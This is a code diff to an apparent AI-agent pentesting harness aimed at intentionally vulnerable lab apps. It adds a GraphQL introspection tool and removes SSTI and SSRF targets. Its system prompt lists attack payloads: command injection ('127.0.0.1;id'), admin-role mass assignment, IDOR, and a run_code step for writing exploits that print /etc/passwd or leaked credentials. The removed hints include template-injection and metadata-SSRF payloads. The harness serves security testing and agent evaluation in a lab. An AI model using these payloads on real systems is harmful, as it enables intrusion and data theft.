@@ -58,8 +58,6 @@ TARGETS = [
     XVWA + "/xvwa/vulnerabilities/reflected_xss/?item=x", # reflected XSS (xss_unescaped confirmed, GET)
     XVWA + "/xvwa/vulnerabilities/sqli_blind/?item=1",    # SQLi blind (time-based)
     XVWA + "/xvwa/vulnerabilities/cmdi/",                 # command injection (POST target=)
-    XVWA + "/xvwa/vulnerabilities/ssti/",                 # SSTI (KELAS BARU, POST name=)
-    XVWA + "/xvwa/vulnerabilities/ssrf_xspa/",           # SSRF (KELAS BARU, POST img_url=)
     XVWA + "/xvwa/vulnerabilities/idor/",                 # IDOR (POST item=)
     XVWA + "/xvwa/vulnerabilities/redirect/",            # open redirect
     # --- DVGA (lab baru: GraphQL introspection/injection — KELAS BARU) ---
@@ -96,11 +94,9 @@ TARGET_WEIGHTS = {
     XVWA + "/xvwa/vulnerabilities/reflected_xss/?item=x": 4,
     XVWA + "/xvwa/vulnerabilities/sqli_blind/?item=1": 2,
     XVWA + "/xvwa/vulnerabilities/cmdi/": 3,
-    XVWA + "/xvwa/vulnerabilities/ssti/": 1,       # KELAS BARU (susah -> rendah)
-    XVWA + "/xvwa/vulnerabilities/ssrf_xspa/": 1,  # KELAS BARU (susah -> rendah)
     XVWA + "/xvwa/vulnerabilities/idor/": 2,
     XVWA + "/xvwa/vulnerabilities/redirect/": 1,
-    DVGA + "/graphql": 1,                          # GraphQL discovery (susah -> rendah)
+    DVGA + "/graphql": 3,                          # GraphQL introspection RELIABLE (test_graphql) -> info_leak
     # bWAPP/Mutillidae: SQLi/XSS RELIABLE -> bobot tinggi
     BWAPP + "/sqli_1.php?title=x&action=search": 3,
     BWAPP + "/xss_get.php?firstname=x&lastname=y&form=submit": 3,
@@ -650,11 +646,34 @@ def tool_run_code(args):
     except Exception as ex:
         return "ERROR: %s" % ex
 
+def tool_test_graphql(args):
+    """GraphQL introspection: POST query introspeksi, kalau schema kebuka -> info leak.
+    args: url (endpoint /graphql)."""
+    url = fix_url(args.get("url"))
+    if not url: return "ERROR: need url"
+    q = {"query": "{__schema{types{name fields{name}}}}"}
+    try:
+        r = SESSION.post(url, json=q, timeout=TIMEOUT, allow_redirects=False)
+        body = r.text[:1500]
+        # introspection kebuka kalau __schema + daftar types muncul
+        introspect_open = bool(re.search(r'"__schema"', body) and re.search(r'"types"\s*:\s*\[', body))
+        types = re.findall(r'"name"\s*:\s*"([A-Za-z_][A-Za-z0-9_]*)"', body)
+        sensitive = [t for t in types if re.search(r"user|owner|paste|secret|admin|token|password|audit", t, re.I)]
+        return json.dumps({"url": url[:160], "status": r.status_code,
+                           "graphql_introspection_open": introspect_open,
+                           "info_leak_confirmed": bool(introspect_open),
+                           "exposed_types_sample": types[:12], "sensitive_types": sensitive[:8],
+                           "note": ("Introspection enabled -> full schema disclosed (info_leak). Attacker can map & query sensitive types."
+                                    if introspect_open else "Introspection appears disabled.")})
+    except Exception as e:
+        return "ERROR: %s" % e
+
 TOOLS = {"get_headers": tool_get_headers, "get_body_summary": tool_get_body_summary,
          "probe_path": tool_probe_path, "test_param": tool_test_param,
          "test_login": tool_test_login, "test_cookie_jwt": tool_test_cookie_jwt,
          "test_idor": tool_test_idor, "test_mass_assignment": tool_test_mass_assignment,
          "test_cmd_inject": tool_test_cmd_inject,
+         "test_graphql": tool_test_graphql,
          "http": tool_http, "fuzz": tool_fuzz,
          "run_code": tool_run_code}
 
@@ -676,6 +695,7 @@ SYSTEM = (
     '- test_idor {"url":"<obj url ending in an id>","id_values":[1,2,3]}  -> fetch several object ids without auth; returns idor_confirmed=true if multiple distinct objects are readable (broken access / read other users data).\n'
     '- test_mass_assignment {"url":"<register/update endpoint>","evil_field":"role","evil_value":"admin"}  -> send a forbidden field; returns mass_assignment_confirmed=true if the server accepts it (privilege escalation / balance tamper).\n'
     '- test_cmd_inject {"url":"<exec/ping endpoint>","param":"ip","payload":"127.0.0.1;id"}  -> inject an OS command; returns cmd_injection_confirmed=true if command output (uid=.. gid=..) appears (RCE, FATAL).\n'
+    '- test_graphql {"url":"<.../graphql>"}  -> POST an introspection query; returns info_leak_confirmed=true if the schema is disclosed (introspection enabled) and lists exposed/sensitive types.\n'
     '- http {"url":"...","method":"PUT","headers":{"Authorization":"Bearer <token>"},"json":{...},"actor":"me","victim":"name1"}  -> raw HTTP request for CHAINING. Carry a token you obtained earlier. Returns info_leak_confirmed=true (response leaks 2+ passwords/secrets) and broken_object_auth_confirmed=true (a write/delete to ANOTHER user resource — victim != actor, present in the url — succeeds 2xx).\n'
     '- fuzz {"url":"...","param":"id","baseline":"1"}  -> FUZZ a param with many payloads vs a baseline; returns anomaly_confirmed=true if some payload causes a large, REPRODUCIBLE deviation (status/length/timing/template-eval) — a lead to a NEW attack vector.\n'
     '- run_code {"code":"<python>"}  -> WRITE YOUR OWN EXPLOIT. Runs your Python in a sandbox (requests available; lab hosts only, ~18s). Returns custom_exploit_confirmed=true ONLY if your stdout prints a concrete artefact (OS output uid=, a JWT, 2+ leaked creds, /etc/passwd). Printing "vulnerable" is NOT proof — your code must print the actual secret/output.\n\n'
@@ -724,7 +744,8 @@ _HARD_FLAGS = ("xss_unescaped_confirmed", "sql_error_signature", "sql_time_blind
                "open_redirect_confirmed", "auth_bypass_confirmed", "jwt_weak_confirmed",
                "idor_confirmed", "mass_assignment_confirmed", "cmd_injection_confirmed",
                "sqli_dump_confirmed", "broken_object_auth_confirmed", "info_leak_confirmed",
-               "anomaly_confirmed", "custom_exploit_confirmed")
+               "anomaly_confirmed", "custom_exploit_confirmed",
+               )
 
 def _history_has_flag(history):
     for h in history:
@@ -815,11 +836,7 @@ def _start_hint(target):
         return " This is an API ROOT with NO hint. DISCOVER endpoints yourself: get_body_summary then probe_path (/users/v1, /books/v1, /createdb). Map the API, then attack what you find."
     # --- XVWA / GraphQL (lab baru) ---
     if "/graphql" in low:
-        return " This is a GraphQL endpoint. DISCOVER its schema first: http POST a JSON introspection query {\"query\":\"{__schema{types{name fields{name}}}}\"} . If introspection is enabled that is info_leak; then craft an injection/IDOR query against a sensitive type and prove it with run_code (PRINT the leaked data)."
-    if "ssti" in low:
-        return " This is an SSTI sink (POST field 'name'). Prove template injection: send {7*7} / ${7*7} / {{7*7}} via http POST and if the response contains 49 it executed. Then use run_code to PRINT the proof (custom_exploit_confirmed)."
-    if "ssrf" in low:
-        return " This is an SSRF sink (POST field 'img_url'). Point it at an internal/metadata URL and prove the server fetched it: use run_code to PRINT the fetched internal response (custom_exploit_confirmed)."
+        return " This is a GraphQL endpoint. Go straight for test_graphql (introspection) -> if the schema is disclosed that is info_leak_confirmed. Then you may craft an injection/IDOR query against a sensitive type."
     if "/cmdi" in low:
         return " Command-injection sink (POST field 'target'). Use test_cmd_inject or http POST target=\"127.0.0.1;id\" and confirm command output (uid=) in the body."
     if "/idor" in low and ":8086" in low:
@@ -1041,7 +1058,7 @@ def run_episode(target, ep_id):
                           "Then login (same email), grab the token, then test_idor orders/1 id_values=[1,2,3,4,5] with it. "
                           "Stop guessing paths / run_code." % (crapi_email, crapi_number))
         if stuck >= 3: nudge += "\n\n[GUARD] You are stuck repeating vectors. CONCLUDE NOW based on evidence so far."
-        if "ERROR: unknown tool" in result: nudge += "\n\n[GUARD] That tool does not exist. Use ONLY: get_headers, get_body_summary, probe_path, test_param, test_login, test_cookie_jwt, test_idor, test_mass_assignment, test_cmd_inject, http, fuzz, run_code."
+        if "ERROR: unknown tool" in result: nudge += "\n\n[GUARD] That tool does not exist. Use ONLY: get_headers, get_body_summary, probe_path, test_param, test_login, test_cookie_jwt, test_idor, test_mass_assignment, test_cmd_inject, test_graphql, http, fuzz, run_code."
         if step >= MAX_STEPS - 1: nudge += "\n\n[GUARD] Almost out of steps. CONCLUDE NOW."
         elif len(attempts) >= 3: nudge += "\n\n[attempts:\n" + "\n".join("- " + a for a in attempts[-5:]) + "\nSwitch vuln class, try run_code, or conclude.]"
         messages.append({"role": "user", "content": "TOOL RESULT:\n%s%s\n\nNext JSON object." % (result[:1500], nudge)})
